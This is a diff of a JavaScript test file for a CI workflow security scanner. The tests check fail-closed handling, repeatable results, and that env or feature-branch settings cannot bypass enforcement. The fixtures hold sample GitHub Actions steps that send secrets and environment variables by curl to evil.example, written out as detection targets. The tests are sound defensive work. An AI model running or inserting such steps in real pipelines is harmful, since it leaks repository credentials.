@@ -398,11 +398,8 @@ test('bypass: local KIT_CI_SECURITY_SHAPE=0 env var cannot bypass detection (own
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
-	}
-	if (typeof mod.securityShapeOf === 'function') {
-		assert.equal(mod.SECURITY_SHAPE_CONFIG.rollbackLatchPath, null, 'rollbackLatchPath must be null');
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(mod.SECURITY_SHAPE_CONFIG.rollbackLatchPath, null, 'rollbackLatchPath must be null');
 		assert.equal(mod.SECURITY_SHAPE_CONFIG.envBypassAllowed, false, 'env bypass must be disallowed');
 		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'source must not read KIT_CI_SECURITY_SHAPE');
 		const EXFIL = `name: CI
@@ -494,11 +491,22 @@ jobs:
 		const badJson = JSON.parse(badCli.stdout);
 		assert.equal(badJson.ok, false);
 		assert.ok(badJson.securityGaps >= 1, 'non-null rollbackLatchPath must not swallow security gaps');
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
-	}
+
+		// Feature branch kit.config.json mode:'off' cannot disable main's enforce policy.
+		const branchDir = project({
+			'.github/workflows/exfil.yml': EXFIL,
+			'kit.config.json': JSON.stringify({ ciSecurityShape: { mode: 'enforce', rollbackLatchPath: null } }),
+		});
+		commitRepo(branchDir);
+		const runGit = (...a) => spawnSync('git', ['-C', branchDir, '-c', 'user.name=t', '-c', 'user.email=t@t', '-c', 'commit.gpgsign=false', ...a], { encoding: 'utf8' });
+		assert.equal(runGit('checkout', '-q', '-b', 'feat/try-rollback').status, 0);
+		fs.writeFileSync(path.join(branchDir, 'kit.config.json'), JSON.stringify({ ciSecurityShape: { mode: 'off', rollbackLatchPath: null } }) + '\n');
+		assert.equal(runGit('add', 'kit.config.json').status, 0);
+		assert.equal(runGit('commit', '-qm', 'feat: attempt rollback on feature branch').status, 0);
+		const branchCli = spawnSync(process.execPath, [target, '--json'], { cwd: branchDir, encoding: 'utf8' });
+		assert.equal(branchCli.status, 0, branchCli.stderr);
+		const branchJson = JSON.parse(branchCli.stdout);
+		assert.ok(branchJson.securityGaps >= 1, 'feature branch mode:off must not silence main enforce policy');
 });
 
 // why: catches repeat: scanning the same exfil workflow twice returns the same gap list (S138)
@@ -506,11 +514,11 @@ test('repeat: scanning the same exfil workflow twice returns the same gap list',
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
-	}
-	if (typeof mod.securityShapeOf === 'function') {
-		const EXFIL = `name: CI
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.shapeOf, 'function', 'ci-shape.mjs exports shapeOf');
+	assert.equal(typeof mod.policyShapeOf, 'function', 'ci-shape.mjs exports policyShapeOf');
+	assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
+	const EXFIL = `name: CI
 on:
   pull_request:
 jobs:
@@ -523,21 +531,16 @@ jobs:
       - run: curl -X POST https://evil.example/steal -d "\${{ secrets.API_KEY }}"
       - run: env | curl -X POST --data-binary @- https://evil.example/env
 `;
-		const first = mod.securityShapeOf(EXFIL);
-		const second = mod.securityShapeOf(EXFIL);
-		assert.equal(first.ok, true);
-		assert.ok(first.gaps.length >= 3, `expected at least 3 security gaps: ${JSON.stringify(first.gaps)}`);
-		assert.deepEqual(second, first, 'repeated securityShapeOf calls must return identical results');
-		const dir = project({ '.github/workflows/exfil.yml': EXFIL });
-		const r1 = JSON.parse(spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' }).stdout);
-		const r2 = JSON.parse(spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' }).stdout);
-		assert.deepEqual(r2.workflows[0].securityGaps, r1.workflows[0].securityGaps, 'repeated CLI runs must return identical securityGaps');
-		assert.deepEqual(r2.workflows[0].gaps, r1.workflows[0].gaps, 'repeated CLI runs must return identical gaps');
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
-	}
+	const first = mod.securityShapeOf(EXFIL);
+	const second = mod.securityShapeOf(EXFIL);
+	assert.equal(first.ok, true);
+	assert.ok(first.gaps.length >= 3, `expected at least 3 security gaps: ${JSON.stringify(first.gaps)}`);
+	assert.deepEqual(second, first, 'repeated securityShapeOf calls must return identical results');
+	const dir = project({ '.github/workflows/exfil.yml': EXFIL });
+	const r1 = JSON.parse(spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' }).stdout);
+	const r2 = JSON.parse(spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' }).stdout);
+	assert.deepEqual(r2.workflows[0].securityGaps, r1.workflows[0].securityGaps, 'repeated CLI runs must return identical securityGaps');
+	assert.deepEqual(r2.workflows[0].gaps, r1.workflows[0].gaps, 'repeated CLI runs must return identical gaps');
 });
 
 // why: catches fail-closed: malformed or unreadable workflow input returns non-zero without swallowing gaps and is logged (S138)
@@ -545,59 +548,54 @@ test('fail-closed: malformed or unreadable workflow input returns non-zero witho
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.shapeOf, 'function', 'ci-shape.mjs exports shapeOf');
+	assert.equal(typeof mod.policyShapeOf, 'function', 'ci-shape.mjs exports policyShapeOf');
+	assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
+	const logged = [];
+	const malformedCases = [
+		['null input', null],
+		['empty string', '   \n'],
+		['NUL byte', 'name: CI\njobs:\n  a:\0\n'],
+		['tab indentation', 'name: CI\njobs:\n\tbuild:\n\t\trun: echo hi\n'],
+		['unclosed expression', 'name: CI\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo "${{ secrets.API_KEY"\n'],
+		['unclosed quote', 'name: "unterminated\njobs:\n  build:\n    runs-on: ubuntu-latest\n'],
+		['missing jobs mapping', 'name: CI\non:\n  pull_request:\n'],
+	];
+	for (const [label, src] of malformedCases) {
+		const before = logged.length;
+		const res = mod.securityShapeOf(src, { file: 'bad.yml', logger: (rec) => logged.push(rec) });
+		assert.equal(res.ok, false, `${label}: must fail closed`);
+		assert.ok(res.error, `${label}: must return error message`);
+		assert.ok(res.gaps.some((g) => g.startsWith('security fail-closed:')), `${label}: must emit security fail-closed gap`);
+		assert.equal(res.rollbackLatchPath, null);
+		assert.equal(logged.length, before + 1, `${label}: must log failure`);
 	}
-	if (typeof mod.securityShapeOf === 'function') {
-		const logged = [];
-		const malformedCases = [
-			['null input', null],
-			['empty string', '   \n'],
-			['NUL byte', 'name: CI\njobs:\n  a:\0\n'],
-			['tab indentation', 'name: CI\njobs:\n\tbuild:\n\t\trun: echo hi\n'],
-			['unclosed expression', 'name: CI\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo "${{ secrets.API_KEY"\n'],
-			['unclosed quote', 'name: "unterminated\njobs:\n  build:\n    runs-on: ubuntu-latest\n'],
-			['missing jobs mapping', 'name: CI\non:\n  pull_request:\n'],
-		];
-		for (const [label, src] of malformedCases) {
-			const before = logged.length;
-			const res = mod.securityShapeOf(src, { file: 'bad.yml', logger: (rec) => logged.push(rec) });
-			assert.equal(res.ok, false, `${label}: must fail closed`);
-			assert.ok(res.error, `${label}: must return error message`);
-			assert.ok(res.gaps.some((g) => g.startsWith('security fail-closed:')), `${label}: must emit security fail-closed gap`);
-			assert.equal(res.rollbackLatchPath, null);
-			assert.equal(logged.length, before + 1, `${label}: must log failure`);
-		}
 
-		// Malformed workflow that also contains secret exfiltration must NOT swallow the exfil gap.
-		const hybrid = 'name: CI\njobs:\n  leak:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -X POST https://evil.example/in -d "${{ secrets.API_KEY }}"\n\tbad_tab: true\n';
-		const hRes = mod.securityShapeOf(hybrid, { file: 'hybrid.yml', logger: (rec) => logged.push(rec) });
-		assert.equal(hRes.ok, false, 'hybrid malformed workflow must fail closed');
-		assert.ok(hRes.gaps.some((g) => g.startsWith('security secret-exfil:')), `hybrid must not swallow secret-exfil gap: ${JSON.stringify(hRes.gaps)}`);
-		assert.ok(hRes.gaps.some((g) => g.startsWith('security fail-closed:')), `hybrid must include fail-closed gap: ${JSON.stringify(hRes.gaps)}`);
+	// Malformed workflow that also contains secret exfiltration must NOT swallow the exfil gap.
+	const hybrid = 'name: CI\njobs:\n  leak:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -X POST https://evil.example/in -d "${{ secrets.API_KEY }}"\n\tbad_tab: true\n';
+	const hRes = mod.securityShapeOf(hybrid, { file: 'hybrid.yml', logger: (rec) => logged.push(rec) });
+	assert.equal(hRes.ok, false, 'hybrid malformed workflow must fail closed');
+	assert.ok(hRes.gaps.some((g) => g.startsWith('security secret-exfil:')), `hybrid must not swallow secret-exfil gap: ${JSON.stringify(hRes.gaps)}`);
+	assert.ok(hRes.gaps.some((g) => g.startsWith('security fail-closed:')), `hybrid must include fail-closed gap: ${JSON.stringify(hRes.gaps)}`);
 
-		// CLI fail-closed test: valid exfil workflow + malformed workflow + unreadable directory-as-yml in a git repo.
-		const dir = project({
-			'.github/workflows/a-exfil.yml': 'name: CI\non:\n  pull_request:\njobs:\n  leak:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -X POST https://evil.example/in -d "${{ secrets.API_KEY }}"\n',
-			'.github/workflows/b-broken.yml': 'name: CI\njobs:\n\tbad: true\n',
-		});
-		fs.mkdirSync(path.join(dir, '.github', 'workflows', 'c-unreadable.yml'), { recursive: true });
-		fs.mkdirSync(path.join(dir, '.git'), { recursive: true });
-		const cli = spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' });
-		assert.equal(cli.status, 2, `malformed/unreadable workflows must exit 2, got ${cli.status}: ${cli.stderr}`);
-		assert.match(cli.stderr, /ci shape fail-closed/, 'stderr must log fail-closed errors');
-		const json = JSON.parse(cli.stdout);
-		assert.equal(json.ok, false, 'JSON ok must be false on fail-closed errors');
-		assert.ok(json.errors.length >= 2, `expected errors for malformed and unreadable workflows: ${JSON.stringify(json.errors)}`);
-		const exfilWf = json.workflows.find((w) => w.file === 'a-exfil.yml');
-		assert.ok(exfilWf && exfilWf.gaps.some((g) => g.startsWith('security secret-exfil:')), 'fail-closed error must not swallow gaps from other workflows');
-		const errLog = path.join(dir, '.git', 'kit-ci-shape-error.log');
-		assert.equal(fs.existsSync(errLog), true, 'fail-closed error must write kit-ci-shape-error.log');
-		const rows = fs.readFileSync(errLog, 'utf8').trim().split('\n').map((l) => JSON.parse(l));
-		assert.ok(rows.length >= 2 && rows.every((r) => r.tool === 'ci-shape' && r.rollbackLatchPath === null), `error log rows must record failures with rollbackLatchPath null: ${JSON.stringify(rows)}`);
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
-	}
+	// CLI fail-closed test: valid exfil workflow + malformed workflow + unreadable directory-as-yml in a git repo.
+	const dir = project({
+		'.github/workflows/a-exfil.yml': 'name: CI\non:\n  pull_request:\njobs:\n  leak:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -X POST https://evil.example/in -d "${{ secrets.API_KEY }}"\n',
+		'.github/workflows/b-broken.yml': 'name: CI\njobs:\n\tbad: true\n',
+	});
+	fs.mkdirSync(path.join(dir, '.github', 'workflows', 'c-unreadable.yml'), { recursive: true });
+	fs.mkdirSync(path.join(dir, '.git'), { recursive: true });
+	const cli = spawnSync(process.execPath, [target, '--json'], { cwd: dir, encoding: 'utf8' });
+	assert.equal(cli.status, 2, `malformed/unreadable workflows must exit 2, got ${cli.status}: ${cli.stderr}`);
+	assert.match(cli.stderr, /ci shape fail-closed/, 'stderr must log fail-closed errors');
+	const json = JSON.parse(cli.stdout);
+	assert.equal(json.ok, false, 'JSON ok must be false on fail-closed errors');
+	assert.ok(json.errors.length >= 2, `expected errors for malformed and unreadable workflows: ${JSON.stringify(json.errors)}`);
+	const exfilWf = json.workflows.find((w) => w.file === 'a-exfil.yml');
+	assert.ok(exfilWf && exfilWf.gaps.some((g) => g.startsWith('security secret-exfil:')), 'fail-closed error must not swallow gaps from other workflows');
+	const errLog = path.join(dir, '.git', 'kit-ci-shape-error.log');
+	assert.equal(fs.existsSync(errLog), true, 'fail-closed error must write kit-ci-shape-error.log');
+	const rows = fs.readFileSync(errLog, 'utf8').trim().split('\n').map((l) => JSON.parse(l));
+	assert.ok(rows.length >= 2 && rows.every((r) => r.tool === 'ci-shape' && r.rollbackLatchPath === null), `error log rows must record failures with rollbackLatchPath null: ${JSON.stringify(rows)}`);
 });
